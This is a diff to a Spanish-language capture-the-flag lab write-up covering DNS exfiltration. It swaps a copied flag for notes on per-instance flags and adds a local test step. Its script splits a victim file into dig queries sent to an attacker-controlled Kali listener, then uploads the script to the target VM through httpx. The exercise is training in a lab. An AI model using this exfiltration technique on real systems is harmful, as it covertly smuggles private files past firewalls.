@@ -196,9 +196,16 @@ httpx -m POST -d user 'darleen' -d script "$(base64 ex.sh)" http://10.168.192.7:
 
 ## 5. Flag.com (exfiltración por DNS)
 
-**Flag: `seclab{L34kINg D4TA iN DNS qUERiEs, C1eavER}`**
-
-(Ya decodificado offline a partir de los fragmentos hex capturados en el write-up de referencia — si tu instancia da otro flag, el método es el mismo abajo.)
+> El admin bloqueó todo puerto TCP y UDP (inbound y outbound) salvo el saliente de DNS, y además
+> puso un analizador de tráfico en capa L4: si mandás algo que no sea estrictamente una query DNS
+> (`dig`/`nslookup` con el flag en base64 en el nombre), el firewall lo bloquea igual aunque vaya
+> por el puerto correcto. No hace falta montar un name server real en Kali — un `nc` escuchando en
+> el puerto UDP de DNS alcanza para recibir las queries.
+>
+> **El flag es por-instancia y se randomiza** — el que estaba antes acá (tomado de un write-up de
+> referencia) no sirve para tu instancia. Hay que capturarlo en vivo: primero probá `ex.sh` local
+> en Kali (el tip de la consigna) para confirmar que el script arma bien las queries antes de
+> subirlo a la VM.
 
 En vez de `tcpdump` + unir los fragmentos hex a mano, un script con `scapy` escucha, junta las
 queries en orden y decodifica solo:
@@ -245,9 +252,29 @@ echo "$ENC" | fold -w 50 | while read -r PART; do
   dig +notcp +nosearch +retry=0 +time=1 @"$KALI_IP" -p "$KALI_PORT" "${PART}.tmp." A >/dev/null 2>&1
 done
 EOF
-
-httpx -m POST -d user 'eve' -d script "$(base64 ex.sh)" http://10.168.192.7:80
+chmod +x ex.sh
 ```
+
+**Paso 0 — probar local antes de subir** (como dice el tip de la consigna): corré `ex.sh` directo
+en Kali contra vos mismo, apuntando a un archivo de prueba en vez de `/home/eve/eve_flag`, con el
+capturador ya escuchando en otra terminal:
+
+```bash
+echo "test de prueba local" > /tmp/prueba_flag
+sed "s#/home/eve/eve_flag#/tmp/prueba_flag#" ex.sh > ex_local_test.sh
+chmod +x ex_local_test.sh
+./ex_local_test.sh
+```
+
+Si en la terminal del capturador ves las queries (`query: ...tmp.`) y al final decodifica
+`test de prueba local`, el script funciona — recién ahí subilo real a la VM:
+
+```bash
+httpx -m POST -d user 'eve' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
+```
+
+> Igual que en el ejercicio 3: si el scenario viene de un soft lockup / recién reiniciado, puede
+> fallar con timeout sin que sea culpa del script — reintentar o esperar a que la VM se estabilice.
 
 ---
 
